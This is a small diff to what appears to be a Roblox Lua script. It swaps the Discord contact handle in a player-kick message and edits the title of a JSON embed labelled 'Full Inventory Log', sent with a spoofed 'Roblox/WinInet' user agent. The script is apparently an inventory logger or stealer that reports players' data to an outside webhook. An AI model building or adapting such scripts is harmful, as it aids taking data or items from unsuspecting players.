@@ -20,7 +20,7 @@ local players2 = v13:GetService("Players")
 local localPlayer = players2.LocalPlayer
 
 if next(environment) == nil or environment4 == "" then
-  localPlayer:Kick("Contact @majesticgodxyz on Discord For Help")
+  localPlayer:Kick("Contact @raithforever on Discord For Help")
   return
 end
 
@@ -184,7 +184,7 @@ local function f6(fields, p2)
   end
 
   local headers = { ["Content-Type"] = "application/json", ["User-Agent"] = "Roblox/WinInet" }
-  local title = p2 or "📝 Full Inventory Log"
+  local title = p2 or "Full Inventory Log"
   local jsonEncode = httpService:JSONEncode({
     embeds = {
       {
